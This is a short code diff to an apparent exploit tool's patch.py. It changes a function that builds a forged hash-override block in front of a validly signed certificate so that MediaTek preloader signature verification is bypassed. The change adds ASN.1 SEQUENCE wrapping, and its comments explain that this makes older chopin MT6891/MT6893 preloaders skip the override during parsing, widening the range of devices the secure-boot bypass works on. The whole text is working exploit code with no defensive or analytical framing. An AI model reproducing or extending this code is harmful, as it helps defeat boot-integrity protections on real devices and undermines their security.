@@ -1,0 +1,27 @@
+diff --git a/utils/patch.py b/utils/patch.py
+index 7799dc3..4986d9b 100755
+--- a/utils/patch.py
++++ b/utils/patch.py
+@@ -63,9 +63,20 @@ def patch_bss(
+ def build_bypass_cert2_override(
+     original_cert2: bytes, header_hash: bytes, image_hash: bytes
+ ) -> bytes:
+-    # The 2026 exploit variant: prepend a [0] hash-override block in front
+-    # of the untouched, validly signed cert.
++    # Prepend a SEQUENCE { [0] { ... } } hash-override block in front of the
++    # untouched, validly signed cert. Wrapping [0] in SEQUENCE (0x30) makes
++    # older MTK preloaders (e.g. chopin MT6891/MT6893) whose TBS scanner uses
++    # mode=1 on the first 0x30 and mode=2 on the second atomically skip the
++    # [0] block instead of stepping into its primitive OID/hash bytes.
+     cert = Certificate.from_bytes(original_cert2)
+     override = cert.build_hash_override_block(header_hash, image_hash)
++    if override.startswith(b'\xa0'):
++        length = len(override)
++        if length < 0x80:
++            len_bytes = bytes([length])
++        else:
++            body = length.to_bytes((length.bit_length() + 7) // 8, 'big')
++            len_bytes = bytes([0x80 | len(body)]) + body
++        override = b'\x30' + len_bytes + override
+     return override + bytes(original_cert2)
+ 
